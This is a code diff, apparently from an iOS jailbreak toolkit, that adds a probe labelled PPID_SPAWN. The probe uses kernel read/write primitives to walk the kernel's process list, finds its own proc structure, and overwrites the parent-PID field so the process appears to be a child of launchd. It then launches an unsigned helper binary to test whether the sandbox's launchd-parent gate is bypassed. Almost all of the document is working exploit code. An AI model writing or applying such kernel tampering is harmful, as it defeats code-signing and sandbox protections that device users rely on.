@@ -9078,3 +9078,82 @@ static void Sel11AbiEntry(void)
 }
 __attribute__((constructor(139)))
 static void Sel11AbiCtor(void){ Sel11AbiEntry(); }
+
+
+// ============================================================================
+// PPID_SPAWN (v107): data-only test of the sandbox execve launchd-parent gate.
+// The sandbox hook kills <unsigned> children whose parent is not launchd.
+// Hypothesis: the check reads the parent proc's ppid field (writable struct
+// proc, not RO).  Probe: locate our proc, find the u32 equal to getppid(),
+// write 1 (launchd) with krw_kwrite64_exact (aligned qword preserving other
+// bytes), then posix_spawn an unsigned helper and observe the wait status.
+// Restore the field afterwards.
+// ============================================================================
+static void PpidSpawnEntry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i)
+        if (strcmp(argv[i], "--ppid-spawn") == 0) hit = YES;
+    if (!hit && getenv("PPID_SPAWN") != NULL) hit = YES;
+    if (!hit) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"PPID_SPAWN begin pid=%d ppid=%d uid=%d", getpid(), getppid(), getuid());
+            EnsureKernelcache();
+            if (!EnsureKRW()) { PLog(@"PPID_SPAWN krw fail"); exit(3); }
+            KRWInfo info = krw_info();
+            BOOL session = info.bulkReadWindowSize != 0 &&
+                krw_kread_bulk_session_begin() == KRWStatusOK;
+            uint64_t head = 0;
+            if (!KReadPtr(gExecLayout.allproc + info.kernelSlide, &head)) { PLog(@"allproc fail"); exit(4); }
+            int32_t selfPid = getpid(), ppid = getppid();
+            uint64_t selfProc = 0, proc = head;
+            for (unsigned w = 0; proc && w < 4096; ++w) {
+                int32_t pid = -1; uint64_t nxt = 0;
+                if (!KRead(proc + gExecLayout.procPidOffset, &pid, 4)) break;
+                if (pid == selfPid) { selfProc = proc; break; }
+                if (!KReadPtr(proc, &nxt)) break;
+                proc = Canon47(nxt);
+            }
+            PLog(@"PPID_SPAWN selfProc=%#llx ppid=%d", selfProc, ppid);
+            if (!selfProc) exit(5);
+            // scan first 0x400 bytes of proc for u32 == ppid
+            uint32_t buf[0x400/4]; memset(buf, 0, sizeof buf);
+            KRead(selfProc, buf, sizeof buf);
+            int found = -1; int nfound = 0;
+            for (int off = 0; off < 0x400; off += 4) {
+                if (buf[off/4] == (uint32_t)ppid) { nfound++; PLog(@"PPID_SPAWN cand off=%#x val=%u", off, buf[off/4]); if (found < 0) found = off; }
+            }
+            PLog(@"PPID_SPAWN scan found=%d nfound=%d", found, nfound);
+            if (found >= 0) {
+                // write 1 into that u32 using qword exact write preserving neighbours
+                uint64_t addr = selfProc + (uint64_t)found;
+                uint64_t q = 0; KRead(addr & ~7ULL, &q, 8);
+                unsigned sh = (unsigned)((addr & 7) * 8);
+                uint64_t nq = (q & ~(0xffffffffULL << sh)) | ((uint64_t)1 << sh);
+                int wr = krw_kwrite64_exact(addr & ~7ULL, nq);
+                uint32_t back = 0; KRead(addr, &back, 4);
+                PLog(@"PPID_SPAWN write rc=%d addr=%#llx back=%u (want 1)", wr, addr, back);
+                // spawn an unsigned helper and observe
+                NSString *bundleBin = [NSBundle.mainBundle.bundlePath stringByAppendingPathComponent:@"jbtool-dev"];
+                chmod(bundleBin.fileSystemRepresentation, 0755);
+                char *av[] = { (char *)bundleBin.fileSystemRepresentation, (char *)"-test", NULL };
+                pid_t cpid = -1; int rc = posix_spawn(&cpid, bundleBin.fileSystemRepresentation, NULL, NULL, av, environ);
+                int wst = 0;
+                if (rc == 0) { for (int k = 0; k < 40; ++k) { if (waitpid(cpid, &wst, WNOHANG) == cpid) break; usleep(50000); } }
+                PLog(@"PPID_SPAWN spawn rc=%d pid=%d wst=%#x sig=%d exited=%d code=%d",
+                     rc, cpid, wst, WIFSIGNALED(wst) ? WTERMSIG(wst) : 0, WIFEXITED(wst), WIFEXITED(wst) ? WEXITSTATUS(wst) : -1);
+                // restore
+                krw_kwrite64_exact(addr & ~7ULL, q);
+                uint32_t back2 = 0; KRead(addr, &back2, 4);
+                PLog(@"PPID_SPAWN restore back=%u", back2);
+            }
+            if (session) krw_kread_bulk_session_end();
+            PLog(@"PPID_SPAWN done");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(140)))
+static void PpidSpawnCtor(void){ PpidSpawnEntry(); }
